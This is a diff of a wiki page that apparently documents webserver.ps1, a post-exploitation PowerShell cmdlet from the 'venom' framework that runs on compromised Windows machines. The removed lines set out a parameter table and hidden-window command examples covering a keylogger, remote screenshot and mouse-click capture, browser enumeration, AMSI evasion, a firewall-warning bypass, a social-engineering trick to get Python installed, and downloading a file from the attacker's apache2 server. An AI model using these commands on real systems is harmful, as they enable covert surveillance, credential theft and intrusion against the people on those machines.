@@ -52,60 +52,18 @@ Most computer systems are designed for use with multiple user accounts, each of 
 
 ![oki3](https://user-images.githubusercontent.com/23490060/103300167-2a932180-49f6-11eb-8611-5e871129772c.png)<br /><br />
 
-** *Advantages Of using this script insted of executing: `python -m http.server LHOST LPORT` on reverse shell prompt* **<br />
-**1º** - This cmdlet uses **Social Engineering** technic to trick target user into installing python http.server (IF needed).<br />
-     And has written to be one venom amsi evasion (handler) auxiliary with the obvious advantages (hidden execution)<br />
-     And an abundance of post-exploitation functions available such as keyloggers, capture desktop screenshots, etc...<br />
-
-**2º** - This script executes the python process (python -m http.server) **detach (background)** from the parent process<br />
-     Contrary to execute the command directly from the reverse tcp shell prompt that the only way to kill the server process<br />
-     its to press **`CTRL+C`** directly from the reverse tcp shell prompt. <= This action will not only stops the server (python)<br />
-     but it also stops our reverse tcp connection. Using webserver.ps1 script prevents this behavior because it runs the server<br />
-     (python orphan process) and the @webserver.ps1 (powershell parent process) on diferent process thread's (detach).<br /><br />
-
-**3º** - This cmdlet also allow users to capture **screenshots** of **MouseClicks** using the [<-SPsr>] parameter, with the<br />
-     help of psr.exe native windows 10 (error report service) LolBin. **Enumerates brower** information using [<-SEnum>]<br />
-     And **Bypass remote firewall 'incoming connection' msg warnings** (administrator or UserLand privileges on shell).<br /><br />
-
-**4º** - This cmdlet allows server **multiple sessions** on diferent ports/directorys allowing us to have many server's working<br />
-![multi3](https://user-images.githubusercontent.com/23490060/99862429-a2696300-2b91-11eb-83b2-9c6169b6d159.png)
-
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/cmdlet-to-download-files-from-compromised-target-machine#octocat-synopsis)**<br />
 
 <br /><br />
 
 ## :octocat: Cmdlet Parameters
 
-|parameter|description|type|default value|
-|---|---|---|---|
-|-SPath|webserver working directory absoluct path (remote)|string|"$Env:userprofile"|
-|-SPort|webserver http port to use (recomended from 8080 to 8999)|int|8086|
-|-SBind|webserver ip address to bind (localhost or Ip Address)|string|$null|
-|-SForce|execute the python windows installer **'xx'** number of times (loop) and check<br />after each execution for python success installation to exit the loop function.<br />**OR** exit loop IF the nº of attemps set by [<**-SForce**>] Parameter is reached|int|0|
-|-STime|execute the python windows installer with **'xx'** delay time in between loops<br />The delay time its set in seconds and adds extra 4 seconds to the total time.<br />**eg:** -STime **26** (**26**+4=30) == Delay of 30 sec between each [<**-SForce**>] loop|int|26|<br />
-|-SRec|Capture remote desktop screenshots before continue webserver execution.<br />The screenshots will be saved on **`$Env:TMP`** remote folder for later review.<br />**Capture 5 remote desktop screenshots:** .\webserver.ps1 -SRec 5|int|0|
-|-SRDelay|Capture remote desktop screenshots with **'xx'** seconds of delay between<br />each capture taken (screenshot capture loop function)|int|2|
-|-SPsr|Capture **`Screenshots of MouseClicks`** for **'xx'** seconds<br />**Remark:** 'The minimum accepted capture time its 8 seconds'.<br />**Capture userclicks + screenshots for 8 seconds:** .\webserver.ps1 -SPsr 8|int|0|
-|-SEnum|Remote Host Web Browser Enumeration<br />DHCP, User-Agent, Default Browser, TCP Headers, TCP connection<br />Active Tab Title, default browser install path, browser version, etc.<br />**Enumerate Browser settings:** .\webserver.ps1 -SEnum True<br /> **Agressive (verbose) enumeration** .\webserver.ps1 -SEnum Verbose|string|False|
-|-Sessions|Enumerate/Kill active @webserver sessions<br />This parameter can not be used together with other parameters<br />**Enumerate active sessions:** .\webserver.ps1 -Sessions List<br />**Stop session by is PID identifier:** .\webserver.ps1 -Sessions 1234|string|False|
-|-SKill  |Kill python (@webserver) remote proccess(s) in **'xx'** seconds<br />This parameter can not be used together with other parameters<br />**Kill the webserver in 2 seconds:** .\webserver.ps1 -SKill 2|int|0|
-|-Download|Downloads File from attacker apache2 webroot to @webserver remote<br />working directory (Remark: 'Double quotes are mandatory in value inputs')<br />This parameter can not be used together with other parameters<br />**Syntax:** .\webserver.ps1 -Download "\<apache2-IP\>,\<FileName.ps1\>"<br />**Download File:** .\webserver.ps1 -Download "192.168.1.73,Client.ps1"|string|False|
-|-Keylogger|Capture remote host keystrokes ($Env:TMP\void.exe\|void.log)<br />**Capture remote host keystrokes:** .\webserver.ps1 -Keylogger Start<br />**Stop keylogger process and delete files:** .\webserver.ps1 -Keylogger Stop|string|False|
-|-EOP|Find missing software patchs for privilege escalation<br />This parameter can not be used together with other parameters<br />**Find missing KB patchs:** .\webserver.ps1 -EOP HOTFIXS<br />**Find missing software patchs:** .\webserver.ps1 -EOP CVE<br/>**Find Missing software Patchs and list KB:** .\webserver.ps1 -EOP ALL|string|False|
+|Function|Argument|Description|
+|---|---|---|
+|Get-HotFixs|$null|Find Unquoted service vulnerable paths (EoP)|
+![oki1](https://user-images.githubusercontent.com/23490060/103299743-23b7df00-49f5-11eb-8e34-798b7e2edfd9.png)<br />
 
 ![rasta-mouse-EOP](https://user-images.githubusercontent.com/23490060/102644892-7f62ac80-4159-11eb-8ad2-83eb7a3318af.png)<br />
-
-<br />
-
-**Some syntax examples.**
-
-    powershell -W 1 -File "$Env:TMP\webserver.ps1"
-    powershell -W 1 -File "$Env:TMP\webserver.ps1" -SPsr 25 -SBind 127.0.0.1 -SPort 8090
-    powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -STime 6 -SRec 3 -SEnum True
-    powershell -W 1 -File "$Env:TMP\webserver.ps1" -SPort 8111 -SPath "$Env:USERPROFILE\Desktop"
-    powershell -W 1 -File "$Env:TMP\webserver.ps1" -Download "192.168.1.73,Client.ps1"
-    powershell -W 1 -File "$Env:TMP\webserver.ps1" -Sessions List
-    powershell -W 1 -File "$Env:TMP\webserver.ps1" -SKill 2
 
 <br /><br />
 
